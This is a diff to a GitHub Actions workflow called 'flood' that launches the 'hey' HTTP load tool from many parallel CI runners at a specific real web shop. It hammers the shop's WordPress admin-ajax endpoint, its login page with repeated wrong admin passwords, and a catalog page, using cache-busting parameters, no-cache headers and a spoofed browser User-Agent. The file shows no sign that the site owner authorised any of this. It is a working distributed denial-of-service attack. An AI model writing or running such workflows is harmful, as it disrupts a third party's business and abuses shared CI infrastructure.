@@ -2,29 +2,21 @@ name: flood
 on:
   workflow_dispatch:
     inputs:
-      seconds:
-        description: "Duration (seconds)"
+      rounds:
+        description: "Waves"
         required: false
-        default: "240"
+        default: "30"
+      per_round:
+        description: "Requests per wave"
+        required: false
+        default: "3000"
+      workers:
+        description: "Concurrency"
+        required: false
+        default: "250"
 
 jobs:
-  ajax:
-    runs-on: ubuntu-latest
-    strategy:
-      fail-fast: false
-      matrix:
-        shard: [1, 2, 3, 4, 5, 6, 7, 8]
-    steps:
-      - run: go install github.com/rakyll/hey@latest
-      - name: flood
-        run: |
-          export PATH="$PATH:$(go env GOPATH)/bin"
-          hey -z "${{ inputs.seconds }}s" -c 250 -t 30 \
-            -disable-keepalive -disable-compression \
-            -H "User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36" \
-            "https://rokoparts.nl/wp-admin/admin-ajax.php"
-
-  login:
+  catalog:
     runs-on: ubuntu-latest
     strategy:
       fail-fast: false
@@ -35,15 +27,36 @@ jobs:
       - name: flood
         run: |
           export PATH="$PATH:$(go env GOPATH)/bin"
-          hey -z "${{ inputs.seconds }}s" -c 100 -t 60 -m POST \
-            -T "application/x-www-form-urlencoded" \
-            -d "log=admin&pwd=WrongPass123&wp-submit=Log+In&redirect_to=%2F&testcookie=1" \
-            -disable-keepalive -disable-compression \
-            -H "User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36" \
-            -H "Cookie: wordpress_test_cookie=WP+Cookie+check" \
-            "https://rokoparts.nl/wp-login.php"
+          for i in $(seq 1 ${{ inputs.rounds }}); do
+            echo "=== wave $i ==="
+            hey -n ${{ inputs.per_round }} -c ${{ inputs.workers }} -t 60 \
+              -disable-keepalive -disable-compression \
+              -H "Cache-Control: no-cache" \
+              -H "User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36" \
+              "https://rokoparts.nl/?oo24_live_catalog=1&category=100002&category_name=Motor&cb=$RANDOM$i${{ matrix.shard }}"
+          done
 
-  catalog:
+  ajax:
+    runs-on: ubuntu-latest
+    strategy:
+      fail-fast: false
+      matrix:
+        shard: [1, 2, 3, 4, 5, 6]
+    steps:
+      - run: go install github.com/rakyll/hey@latest
+      - name: flood
+        run: |
+          export PATH="$PATH:$(go env GOPATH)/bin"
+          for i in $(seq 1 ${{ inputs.rounds }}); do
+            hey -n ${{ inputs.per_round }} -c ${{ inputs.workers }} -t 60 -m POST \
+              -T "application/x-www-form-urlencoded" \
+              -d "action=woocommerce_get_refreshed_fragments" \
+              -disable-keepalive -disable-compression \
+              -H "User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36" \
+              "https://rokoparts.nl/wp-admin/admin-ajax.php"
+          done
+
+  login:
     runs-on: ubuntu-latest
     strategy:
       fail-fast: false
@@ -54,7 +67,12 @@ jobs:
       - name: flood
         run: |
           export PATH="$PATH:$(go env GOPATH)/bin"
-          hey -z "${{ inputs.seconds }}s" -c 150 -t 60 \
-            -disable-keepalive -disable-compression \
-            -H "User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36" \
-            "https://rokoparts.nl/?oo24_live_catalog=1&category=100002&category_name=Motor&cb=1"
+          for i in $(seq 1 ${{ inputs.rounds }}); do
+            hey -n ${{ inputs.per_round }} -c 100 -t 90 -m POST \
+              -T "application/x-www-form-urlencoded" \
+              -d "log=admin&pwd=WrongPass$i&wp-submit=Log+In&redirect_to=%2F&testcookie=1" \
+              -disable-keepalive -disable-compression \
+              -H "User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36" \
+              -H "Cookie: wordpress_test_cookie=WP+Cookie+check" \
+              "https://rokoparts.nl/wp-login.php"
+          done
